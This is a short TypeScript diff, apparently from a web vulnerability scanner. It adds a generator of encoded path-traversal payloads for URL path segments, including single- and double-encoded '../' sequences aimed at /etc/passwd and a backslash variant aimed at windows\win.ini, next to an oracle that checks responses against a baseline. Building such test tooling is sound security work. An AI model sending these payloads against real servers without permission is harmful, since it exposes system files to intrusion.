@@ -29,3 +29,17 @@ export function lfiOracle(input: { body: string; marker: RegExp; baseline?: stri
   if (input.baseline && input.marker.test(input.baseline)) return { verdict: "lead", reason: "the marker is already in the baseline response: not caused by the traversal" };
   return { verdict: "proven", reason: "the response returned a system file's own content (absent from the baseline)" };
 }
+
+/**
+ * Traversal payloads for a PATH SEGMENT (`/files/__INJECT__`). Every slash is
+ * encoded: a URL parser collapses a literal `../` before the request leaves, and
+ * the flaw only exists where the server decodes the segment after routing.
+ */
+export function pathTraversalPayloads(): { payload: string; marker: RegExp; what: string }[] {
+  const all = traversalPayloads();
+  const unix = all[0]!.marker, win = all[all.length - 1]!.marker;
+  const out: { payload: string; marker: RegExp; what: string }[] = [];
+  for (const [up, sep] of [["..%2f", "%2f"], ["%2e%2e%2f", "%2f"], ["..%252f", "%252f"], ["....%2f%2f", "%2f"]] as const) out.push({ payload: `${up.repeat(8)}etc${sep}passwd`, marker: unix, what: "/etc/passwd" });
+  out.push({ payload: `${"..%5c".repeat(8)}windows%5cwin.ini`, marker: win, what: "windows\\win.ini" });
+  return out;
+}
